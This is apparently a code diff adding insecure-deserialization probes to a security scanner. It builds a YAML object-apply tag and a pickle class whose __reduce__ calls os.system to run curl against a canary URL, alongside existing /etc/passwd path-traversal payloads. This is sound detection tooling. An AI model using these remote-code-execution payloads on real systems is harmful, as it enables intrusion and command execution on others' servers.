@@ -175,6 +175,49 @@ def xxe_probes(canary) -> list[Probe]:  # noqa: ANN001
     ]
 
 
+_DESER_HINTS = (
+    "config", "data", "payload", "state", "blob", "yaml", "yml", "pickle",
+    "serialized", "cache", "session", "params", "settings", "body", "content",
+    "obj", "object", "value", "doc", "document", "input",
+)
+
+
+def insecure_deser_probes(canary) -> list[Probe]:  # noqa: ANN001
+    # Two object graphs that run `curl canary` when reconstructed: a YAML
+    # python/object/apply tag (fires under yaml.unsafe_load / Loader=Loader) and
+    # a pickle whose __reduce__ shells out (fires under pickle.loads). A benign
+    # safe_load / json.loads parses both as inert data -> no hit -> no finding.
+    import base64
+    import os
+    import pickle
+
+    yaml_token = canary.new_token()
+    pickle_token = canary.new_token()
+    yaml_payload = (
+        f'!!python/object/apply:os.system ["curl -s {canary.url_for(yaml_token)}"]'
+    )
+
+    class _ReduceRCE:
+        def __reduce__(self):  # noqa: D401
+            return (os.system, (f"curl -s {canary.url_for(pickle_token)}",))
+
+    pickle_payload = base64.b64encode(pickle.dumps(_ReduceRCE())).decode()
+    return [
+        Probe(
+            bug_class=BugClass.INSECURE_DESERIALIZATION,
+            payload=yaml_payload,
+            token=yaml_token,
+            field_hints=_DESER_HINTS,
+        ),
+        Probe(
+            bug_class=BugClass.INSECURE_DESERIALIZATION,
+            payload=pickle_payload,
+            token=pickle_token,
+            field_hints=_DESER_HINTS,
+        ),
+    ]
+
+
 def path_traversal_probes(_canary) -> list[Probe]:  # noqa: ANN001
     payloads = [
         "/etc/passwd",
@@ -198,4 +241,5 @@ def all_probe_generators():
         sql_injection_probes,
         template_injection_probes,
         xxe_probes,
+        insecure_deser_probes,
     ]
